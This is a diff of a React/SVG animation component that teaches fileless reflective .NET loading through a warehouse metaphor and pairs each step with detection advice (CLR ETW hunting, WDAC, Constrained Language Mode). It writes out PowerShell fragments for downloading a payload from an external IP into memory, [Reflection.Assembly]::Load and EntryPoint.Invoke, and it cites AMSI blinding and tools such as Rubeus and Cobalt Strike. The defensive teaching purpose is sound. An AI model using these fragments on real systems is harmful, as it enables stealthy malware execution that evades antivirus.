@@ -12,46 +12,38 @@ const BEATS = [
   {
     id: 0,
     tag: '01',
-    title: 'WebClient.DownloadData streams 184 KB straight into RAM over HTTPS',
-    story:
-      'An overhead pneumatic glass air-tube drops glowing metallic components straight into the workshop from outside without opening the warehouse door.',
-    technical:
-      '(New-Object Net.WebClient).DownloadData("https://198.51.100.74/assets/stage2.bin") -> Sysmon EID 3 logged; 0 bytes on NTFS.',
+    title: 'With AMSI blinded, PowerShell decodes a Base64 .NET assembly directly into a byte[] array in RAM',
+    story: 'A pneumatic air-capsule drops from the ceiling chute without ever touching the floor scale.',
+    technical: 'Zero bytes are written to NTFS disk, bypassing traditional on-write file antivirus scanners.',
   },
   {
     id: 1,
     tag: '02',
-    title: 'NTFS disk scale stays flat at 0.0 kg (Sysmon Event ID 11 silent)',
-    story:
-      'The warehouse receiving door stays padlocked and the digital floor scale never moves above zero kilograms.',
-    technical:
-      'Zero FileCreate operations occur on disk, bypassing file-hash AV and Sysmon Event ID 11 completely.',
+    title: 'System.Reflection.Assembly.Load(byte[]) maps and JIT-compiles the offensive .NET payload in memory',
+    story: 'A violet hover-drone assembles itself mid-air inside the workshop while the floor scale reads 0.0 kg.',
+    technical: 'CLR allocates private executable JIT memory regions with zero backing file path on disk.',
   },
   {
     id: 2,
     tag: '03',
-    title: '[Assembly]::Load($bytes) maps unbacked MEM_PRIVATE RWX PE in RAM',
-    story:
-      'The floating metallic parts converge mid-air on the levitation ring, snapping into a spinning reconnaissance drone cleanly above the floor.',
-    technical:
-      'ReflectiveLoader / CLR maps MZ/PE (4D 5A 90 00) at 0x000001E4A2100000 (MEM_PRIVATE RWX), resolves IAT + relocations, calls entry point.',
+    title: 'EntryPoint.Invoke() executes Rubeus, SharpHound, or Cobalt Strike Beacon straight inside powershell.exe',
+    story: 'The hovering drone begins scanning the enterprise vault from inside an approved workshop host.',
+    technical: 'Process tree still looks like ordinary powershell.exe with no suspicious child binary on disk.',
   },
   {
     id: 3,
     tag: '04',
-    title: 'Correlating Sysmon EID 3 + .NET ETW EID 152 catches fileless execution',
-    story:
-      'Even with zero floor weight, the control room catches the inbound air-tube delivery paired with a brand-new mid-air assembly carrying no warehouse receipt.',
-    technical:
-      'Microsoft-Windows-DotNETRuntime ETW EID 152 records AssemblyLoad with FullyQualifiedPath = "" (memory-only).',
+    title: 'Microsoft-Windows-DotNETRuntime ETW (AssemblyLoad_V1) catches fileless reflective loads',
+    story: 'An emerald optical beam locks onto the hovering drone and reveals it has no registration papers on the floor.',
+    technical: 'Alert on CLR ETW AssemblyLoad events with ModuleILPath empty / memory-only + unbacked RX/RWX call stacks.',
   },
 ];
 
 const CAMERAS = [
   { id: 'WIDE', transform: 'scale(1)' },
-  { id: 'HTTPS STREAM', transform: 'scale(1.22) translate(50px, -25px)' },
-  { id: 'ZERO DISK', transform: 'scale(1.24) translate(-40px, -95px)' },
-  { id: 'REFLECTIVE RAM', transform: 'scale(1.26) translate(-220px, -35px)' },
+  { id: 'BYTE STREAM', transform: 'scale(1.24) translate(105px, -20px)' },
+  { id: 'CLR LOAD', transform: 'scale(1.26) translate(-10px, -20px)' },
+  { id: 'CLR ETW', transform: 'scale(1.24) translate(-40px, -110px)' },
 ];
 
 export function AmsiStep4ReflectiveLoadClip() {
@@ -59,39 +51,31 @@ export function AmsiStep4ReflectiveLoadClip() {
     const q = (sel: string) => root.querySelectorAll(sel);
     const tl = gsap.timeline();
 
-    tl.set(q('.https-stream, .ram-pipe'), { strokeDasharray: 280, strokeDashoffset: 280 });
-    tl.set(q('.pe-section'), { autoAlpha: 0, y: 18 });
-    tl.set(q('.ntfs-zero, .etw-152'), { autoAlpha: 0, y: 12 });
+    tl.set(q('.amsi4-bytes'), { y: -24, opacity: 0.25 });
+    tl.set(q('.amsi4-w1, .amsi4-w2'), { strokeDasharray: 220, strokeDashoffset: 220 });
+    tl.set(q('.amsi4-mid'), { opacity: 0.3 });
+    tl.set(q('.amsi4-drone'), { scale: 0.85, opacity: 0, transformOrigin: '170px 64px' });
+    tl.set(q('.amsi4-right'), { opacity: 0.28 });
+    tl.set(q('.amsi4-bar'), { opacity: 0.25, y: 12 });
 
-    // Beat 0: HTTPS stream into RAM byte array
-    tl.addLabel('beat0');
-    tl.call(() => setBeat(0), [], 'beat0');
-    tl.to(q('.https-stream'), { strokeDashoffset: 0, duration: clipPace.travel, ease: 'none' }, 'beat0');
+    tl.addLabel('b0').call(() => setBeat(0), [], 'b0');
+    tl.to(q('.amsi4-bytes'), { y: 0, opacity: 1, duration: clipPace.travel, ease: 'back.out(1.4)' }, 'b0');
+    tl.to(q('.amsi4-w1'), { strokeDashoffset: 0, duration: clipPace.travel, ease: 'none' }, 'b0');
     tl.to({}, { duration: clipPace.hold });
 
-    // Beat 1: NTFS disk remains 0 bytes
-    tl.addLabel('beat1');
-    tl.call(() => setBeat(1), [], 'beat1');
-    tl.to(q('.ntfs-zero'), { autoAlpha: 1, y: 0, duration: 0.6, ease: 'power2.out' }, 'beat1');
+    tl.addLabel('b1').call(() => setBeat(1), [], 'b1');
+    tl.to(q('.amsi4-mid'), { opacity: 1, duration: 0.45, ease: 'power2.out' }, 'b1');
+    tl.to(q('.amsi4-drone'), { scale: 1, opacity: 1, duration: clipPace.teach, ease: 'back.out(1.5)' }, 'b1+=0.2');
     tl.to({}, { duration: clipPace.hold });
 
-    // Beat 2: Assembly.Load maps unbacked MEM_PRIVATE RWX sections mid-air
-    tl.addLabel('beat2');
-    tl.call(() => setBeat(2), [], 'beat2');
-    tl.to(q('.ram-pipe'), { strokeDashoffset: 0, duration: clipPace.teach, ease: 'none' }, 'beat2');
-    tl.to(
-      q('.pe-section'),
-      { autoAlpha: 1, y: 0, duration: 0.55, stagger: 0.22, ease: 'back.out(1.4)' },
-      'beat2+=0.3'
-    );
+    tl.addLabel('b2').call(() => setBeat(2), [], 'b2');
+    tl.to(q('.amsi4-w2'), { strokeDashoffset: 0, duration: 0.75, ease: 'none' }, 'b2');
+    tl.to(q('.amsi4-right'), { opacity: 1, duration: 0.5, ease: 'power2.out' }, 'b2+=0.18');
     tl.to({}, { duration: clipPace.hold });
 
-    // Beat 3: CLR ETW 152 detection strip
-    tl.addLabel('beat3');
-    tl.call(() => setBeat(3), [], 'beat3');
-    tl.to(q('.etw-152'), { autoAlpha: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'beat3');
+    tl.addLabel('b3').call(() => setBeat(3), [], 'b3');
+    tl.to(q('.amsi4-bar'), { opacity: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'b3');
     tl.to({}, { duration: clipPace.end });
-
     return tl;
   }, []);
 
@@ -108,155 +92,166 @@ export function AmsiStep4ReflectiveLoadClip() {
         viewBox="0 0 1200 640"
         className="block h-full w-full"
         role="img"
-        aria-label="HTTPS stager streams 184 KB directly into RAM byte array bypassing NTFS disk with zero Sysmon EID 11 while Assembly.Load maps unbacked MEM_PRIVATE RWX at 0x000001E4A2100000 logged by CLR ETW EID 152"
+        aria-label="Fileless reflective .NET Assembly.Load(byte[]) executing in RAM with zero disk writes and caught by CLR ETW"
       >
+        <defs>
+          <linearGradient id="amsi4-slate" x1="0" y1="0" x2="0" y2="1">
+            <stop offset="0%" stopColor="#1e293b" />
+            <stop offset="100%" stopColor="#0b1220" />
+          </linearGradient>
+        </defs>
+
         <FilmBackdrop prefix="amsi4" />
 
         <text x="28" y="30" fill="#94a3b8" fontSize="12" fontFamily={FONT} letterSpacing="0.12em">
-          FILELESS DELIVERY · WebClient.DownloadData → [Assembly]::Load($bytes)
+          REFLECTIVE .NET ASSEMBLY.LOAD(BYTE[]) · ZERO-DISK RAM EXECUTION
         </text>
         <text x="1172" y="30" textAnchor="end" fill="#64748b" fontSize="12" fontFamily={FONT}>
-          0 Disk Bytes · MEM_PRIVATE RWX
+          FLOOR SCALE: 0.0 KG · CLR ETW
         </text>
 
-        {/* Left: HTTPS Stager */}
-        <g transform="translate(46, 108)">
-          <rect width="240" height="175" rx="14" fill="#280b18" stroke="#f43f5e" strokeWidth="2.5" />
-          <text x="18" y="32" fill="#fda4af" fontSize="12" fontFamily={FONT} fontWeight="700">
-            EXTERNAL STAGER
-          </text>
-          <text x="18" y="68" fill="#f8fafc" fontSize="19" fontFamily={FONT} fontWeight="800">
-            198.51.100.74
-          </text>
-          <text x="18" y="96" fill="#cbd5e1" fontSize="13" fontFamily={FONT}>
-            TCP/443 · TLS 1.3
-          </text>
-          <text x="18" y="128" fill="#fb7185" fontSize="12.5" fontFamily={FONT}>
-            /assets/stage2.bin (184 KB)
-          </text>
-          <text x="18" y="156" fill="#fbbf24" fontSize="11.5" fontFamily={FONT}>
-            Logged by Sysmon EID 3
-          </text>
-        </g>
-
-        {/* Stream Arrow 1 */}
-        <path
-          className="https-stream"
-          d="M 292 195 L 408 195"
-          fill="none"
-          stroke="#a855f7"
-          strokeWidth="4.5"
-          strokeLinecap="round"
-        />
-        <text x="350" y="177" textAnchor="middle" fill="#d8b4fe" fontSize="11.5" fontFamily={FONT}>
-          byte[] RAM
+        {/* Left Bay: Encoded Payload Stream */}
+        <rect x="38" y="102" width="292" height="368" rx="16" fill="url(#amsi4-slate)" stroke="#a855f7" strokeWidth="2.4" />
+        <rect x="54" y="114" width="260" height="34" rx="6" fill="#3b0764" stroke="#a855f7" strokeWidth="1.2" />
+        <text x="184" y="136" textAnchor="middle" fill="#e9d5ff" fontSize="12" fontWeight="700" fontFamily={FONT}>
+          MEMORY-ONLY BYTE[] PAYLOAD
         </text>
 
-        {/* Middle: Managed RAM Buffer */}
-        <g transform="translate(416, 108)">
-          <rect width="268" height="175" rx="14" fill="#172033" stroke="#8b5cf6" strokeWidth="2.5" />
-          <text x="18" y="32" fill="#c4b5fd" fontSize="12" fontFamily={FONT} fontWeight="700">
-            VOLATILE RAM BUFFER
-          </text>
-          <text x="18" y="68" fill="#f8fafc" fontSize="19" fontFamily={FONT} fontWeight="800">
-            DownloadData()
-          </text>
-          <text x="18" y="100" fill="#cbd5e1" fontSize="13" fontFamily={FONT}>
-            AMSI Blind (E_INVALIDARG)
-          </text>
-          <text x="18" y="130" fill="#a78bfa" fontSize="13" fontFamily={FONT}>
-            byte[] $bytes = 184 KB
-          </text>
-          <text x="18" y="158" fill="#6ee7b7" fontSize="12" fontFamily={FONT}>
-            Never written to NTFS
-          </text>
+        <g transform="translate(58, 174)">
+          <g className="amsi4-bytes">
+            <rect x="0" y="0" width="252" height="122" rx="10" fill="#090f1a" stroke="#a855f7" strokeWidth="2" />
+            <text x="126" y="30" textAnchor="middle" fill="#e9d5ff" fontSize="11.5" fontWeight="800" fontFamily={FONT}>
+              4D 5A 90 00 03 00 ...
+            </text>
+            <text x="126" y="58" textAnchor="middle" fill="#fde68a" fontSize="10.2" fontFamily={FONT}>
+              FromBase64String() in RAM
+            </text>
+            <text x="126" y="84" textAnchor="middle" fill="#7dd3fc" fontSize="10" fontFamily={FONT}>
+              Disk Writes: 0 bytes (Fileless)
+            </text>
+            <text x="126" y="106" textAnchor="middle" fill="#fda4af" fontSize="9.8" fontFamily={FONT}>
+              AMSI scan skipped via Step #3
+            </text>
+          </g>
         </g>
 
-        {/* Stream Arrow 2 */}
-        <path
-          className="ram-pipe"
-          d="M 690 195 L 792 195"
-          fill="none"
-          stroke="#f59e0b"
-          strokeWidth="4.5"
-          strokeLinecap="round"
-        />
-        <text x="741" y="177" textAnchor="middle" fill="#fbbf24" fontSize="11.5" fontFamily={FONT}>
-          Reflective
+        <rect x="58" y="318" width="252" height="130" rx="10" fill="#0f172a" stroke="#475569" />
+        <text x="184" y="350" textAnchor="middle" fill="#cbd5e1" fontSize="11" fontWeight="700" fontFamily={FONT}>
+          REFLECTIVE LOAD CALL
+        </text>
+        <text x="184" y="378" textAnchor="middle" fill="#e9d5ff" fontSize="10" fontFamily={FONT}>
+          [Reflection.Assembly]::Load($b)
+        </text>
+        <text x="184" y="404" textAnchor="middle" fill="#fda4af" fontSize="10" fontFamily={FONT}>
+          .EntryPoint.Invoke($null, $args)
         </text>
 
-        {/* Right: Unbacked MEM_PRIVATE RWX Allocation */}
-        <g transform="translate(800, 80)">
-          <rect width="352" height="312" rx="16" fill="#1b1128" stroke="#c084fc" strokeWidth="2.5" />
-          <text x="20" y="32" fill="#e9d5ff" fontSize="12" fontFamily={FONT} fontWeight="800">
-            UNBACKED MEM_PRIVATE RWX (0x40)
-          </text>
-          <text x="20" y="58" fill="#facc15" fontSize="14.5" fontFamily={FONT} fontWeight="800">
-            Base: 0x000001E4A2100000
-          </text>
+        {/* Connector 1 */}
+        <line x1="332" y1="228" x2="396" y2="228" stroke="#334155" strokeWidth="10" strokeLinecap="round" />
+        <line className="amsi4-w1" x1="334" y1="228" x2="394" y2="228" stroke="#a855f7" strokeWidth="4.5" strokeDasharray="10 6" />
 
-          <g transform="translate(20, 80)">
-            <g className="pe-section">
-              <rect width="312" height="58" rx="10" fill="#450a0a" stroke="#f43f5e" strokeWidth="2" />
-              <text x="16" y="24" fill="#fda4af" fontSize="12" fontFamily={FONT} fontWeight="700">
-                1. MZ / PE HEADER IN RAM
-              </text>
-              <text x="16" y="46" fill="#fef2f2" fontSize="13" fontFamily={FONT}>
-                4D 5A 90 00 · FileObject = NULL
-              </text>
-            </g>
-          </g>
-
-          <g transform="translate(20, 152)">
-            <g className="pe-section">
-              <rect width="312" height="58" rx="10" fill="#422006" stroke="#f59e0b" strokeWidth="2" />
-              <text x="16" y="24" fill="#fde047" fontSize="12" fontFamily={FONT} fontWeight="700">
-                2. RELOCATIONS &amp; IAT RESOLVED
-              </text>
-              <text x="16" y="46" fill="#fef3c7" fontSize="13" fontFamily={FONT}>
-                Manual Load without LoadLibraryW
-              </text>
-            </g>
-          </g>
-
-          <g transform="translate(20, 224)">
-            <g className="pe-section">
-              <rect width="312" height="64" rx="10" fill="#052e16" stroke="#10b981" strokeWidth="2" />
-              <text x="16" y="26" fill="#6ee7b7" fontSize="12" fontFamily={FONT} fontWeight="700">
-                3. ENTRY POINT EXECUTES LIVE
-              </text>
-              <text x="16" y="49" fill="#ecfdf5" fontSize="13" fontFamily={FONT}>
-                Stage2Recon runs inside PID 5412
-              </text>
-            </g>
-          </g>
-        </g>
-
-        {/* Bottom-Left: Untouched NTFS Disk Scale */}
-        <g transform="translate(46, 324)">
-          <g className="ntfs-zero">
-            <rect width="638" height="108" rx="14" fill="#0f172a" stroke="#64748b" strokeWidth="2" strokeDasharray="8 5" />
-            <text x="22" y="34" fill="#94a3b8" fontSize="12.5" fontFamily={FONT} fontWeight="800">
-              NTFS DISK FLOOR SCALE: 0.0 KG (ZERO DISK WRITES)
+        {/* Center Bay: CLR Unbacked Memory Execution */}
+        <g transform="translate(398, 102)">
+          <g className="amsi4-mid">
+            <rect x="0" y="0" width="388" height="368" rx="16" fill="url(#amsi4-slate)" stroke="#a855f7" strokeWidth="2.4" />
+            <rect x="16" y="12" width="356" height="34" rx="6" fill="#3b0764" stroke="#a855f7" strokeWidth="1.2" />
+            <text x="194" y="34" textAnchor="middle" fill="#e9d5ff" fontSize="12" fontWeight="700" fontFamily={FONT}>
+              .NET CLR · UNBACKED JIT REGION
             </text>
-            <text x="22" y="68" fill="#cbd5e1" fontSize="14" fontFamily={FONT}>
-              Sysmon Event ID 11 (FileCreate) = NONE · On-disk file scanners see 0 bytes.
+
+            <g transform="translate(24, 68)">
+              <g className="amsi4-drone">
+                <rect x="0" y="0" width="340" height="132" rx="10" fill="#1e0836" stroke="#c084fc" strokeWidth="2.2" />
+                <text x="170" y="34" textAnchor="middle" fill="#fef08a" fontSize="12" fontWeight="800" fontFamily={FONT}>
+                  LEVITATING UNBACKED ASSEMBLY
+                </text>
+                <text x="170" y="64" textAnchor="middle" fill="#e9d5ff" fontSize="10.5" fontFamily={FONT}>
+                  MEM_PRIVATE · PAGE_EXECUTE_READWRITE
+                </text>
+                <text x="170" y="92" textAnchor="middle" fill="#fda4af" fontSize="10.2" fontFamily={FONT}>
+                  Mapped File Path: &lt;NONE / EMPTY&gt;
+                </text>
+                <text x="170" y="116" textAnchor="middle" fill="#cbd5e1" fontSize="9.8" fontFamily={FONT}>
+                  Executes directly inside powershell.exe PID
+                </text>
+              </g>
+            </g>
+
+            <rect x="24" y="220" width="340" height="128" rx="10" fill="#090f1a" stroke="#475569" />
+            <text x="194" y="250" textAnchor="middle" fill="#7dd3fc" fontSize="11" fontWeight="700" fontFamily={FONT}>
+              WHY DISK AV MISSES THIS
+            </text>
+            <text x="194" y="278" textAnchor="middle" fill="#e2e8f0" fontSize="10" fontFamily={FONT}>
+              No Sysmon EID 11 (FileCreate) occurs
+            </text>
+            <text x="194" y="302" textAnchor="middle" fill="#fde68a" fontSize="10" fontFamily={FONT}>
+              No Sysmon EID 1 (ProcessCreate) for payload
+            </text>
+            <text x="194" y="326" textAnchor="middle" fill="#86efac" fontSize="10" fontFamily={FONT}>
+              Must inspect CLR ETW + memory call stacks!
             </text>
           </g>
         </g>
 
-        {/* Bottom Witness: .NET ETW EID 152 */}
-        <g transform="translate(46, 466)">
-          <g className="etw-152">
-            <rect width="1106" height="118" rx="14" fill="#052e16" stroke="#10b981" strokeWidth="2.5" />
-            <text x="24" y="34" fill="#34d399" fontSize="13" fontFamily={FONT} fontWeight="800">
-              DETECT CORRELATION · Sysmon EID 3 (198.51.100.74:443) + DotNETRuntime ETW EID 152
+        {/* Connector 2 */}
+        <line x1="788" y1="228" x2="852" y2="228" stroke="#334155" strokeWidth="10" strokeLinecap="round" />
+        <line className="amsi4-w2" x1="790" y1="228" x2="850" y2="228" stroke="#22c55e" strokeWidth="4.5" strokeDasharray="10 6" />
+
+        {/* Right Bay: CLR ETW Optical Catch */}
+        <g transform="translate(854, 102)">
+          <g className="amsi4-right">
+            <rect x="0" y="0" width="308" height="368" rx="16" fill="url(#amsi4-slate)" stroke="#22c55e" strokeWidth="2.4" />
+            <rect x="16" y="12" width="276" height="34" rx="6" fill="#052e16" stroke="#22c55e" strokeWidth="1.2" />
+            <text x="154" y="34" textAnchor="middle" fill="#86efac" fontSize="12" fontWeight="700" fontFamily={FONT}>
+              DOTNET RUNTIME ETW CATCH
             </text>
-            <text x="24" y="68" fill="#ecfdf5" fontSize="14.5" fontFamily={FONT}>
-              AssemblyLoad: Name=&quot;Stage2Recon&quot;  |  FullyQualifiedPath=&quot;&quot; (EMPTY = MEMORY-ONLY!)
+
+            <rect x="24" y="68" width="260" height="136" rx="10" fill="#052e16" stroke="#34d399" strokeWidth="2" />
+            <text x="154" y="98" textAnchor="middle" fill="#86efac" fontSize="11.5" fontWeight="800" fontFamily={FONT}>
+              ASSEMBLYLOAD_V1 ALERT
             </text>
-            <text x="24" y="96" fill="#6ee7b7" fontSize="12.5" fontFamily={FONT}>
-              Hunting empty-path CLR loads alongside unbacked MEM_PRIVATE RWX MZ headers catches fileless implants.
+            <text x="154" y="126" textAnchor="middle" fill="#fef08a" fontSize="10.2" fontFamily={FONT}>
+              ModuleILPath: &quot;&quot; (Dynamic RAM)
+            </text>
+            <text x="154" y="152" textAnchor="middle" fill="#f8fafc" fontSize="10" fontFamily={FONT}>
+              AssemblyFlags: 0x00000002 (Dynamic)
+            </text>
+            <text x="154" y="178" textAnchor="middle" fill="#fda4af" fontSize="10" fontFamily={FONT}>
+              Matches Rubeus / SharpHound metadata
+            </text>
+
+            <rect x="24" y="224" width="260" height="126" rx="10" fill="#090f1a" stroke="#38bdf8" strokeWidth="1.6" />
+            <text x="154" y="254" textAnchor="middle" fill="#7dd3fc" fontSize="11" fontWeight="700" fontFamily={FONT}>
+              PREVENTION CONTROLS
+            </text>
+            <text x="154" y="282" textAnchor="middle" fill="#e2e8f0" fontSize="10" fontFamily={FONT}>
+              • WDAC Dynamic Code Security
+            </text>
+            <text x="154" y="306" textAnchor="middle" fill="#e2e8f0" fontSize="10" fontFamily={FONT}>
+              • PowerShell Constrained Language
+            </text>
+            <text x="154" y="330" textAnchor="middle" fill="#fde68a" fontSize="10" fontFamily={FONT}>
+              • EDR Call-Stack Spoof Detection
+            </text>
+          </g>
+        </g>
+
+        {/* Bottom Telemetry Bar */}
+        <g transform="translate(88, 506)">
+          <g className="amsi4-bar">
+            <rect x="0" y="0" width="1024" height="90" rx="12" fill="#1e1b4b" stroke="#818cf8" strokeWidth="2.4" />
+            <rect x="18" y="18" width="154" height="54" rx="8" fill="#312e81" stroke="#a5b4fc" strokeWidth="1.6" />
+            <text x="95" y="42" textAnchor="middle" fill="#e0e7ff" fontSize="12" fontWeight="700" fontFamily={FONT}>
+              FILELESS CLR
+            </text>
+            <text x="95" y="60" textAnchor="middle" fill="#fde68a" fontSize="10" fontFamily={FONT}>
+              MITRE T1620
+            </text>
+            <text x="194" y="40" fill="#e0e7ff" fontSize="13.5" fontWeight="700" fontFamily={FONT}>
+              HUNT RULE: Monitor Microsoft-Windows-DotNETRuntime ETW for in-memory AssemblyLoad with empty IL path
+            </text>
+            <text x="194" y="66" fill="#fde68a" fontSize="11.5" fontFamily={FONT}>
+              Enforce PowerShell Constrained Language Mode + WDAC to block both AMSI patching and untrusted Assembly.Load
             </text>
           </g>
         </g>
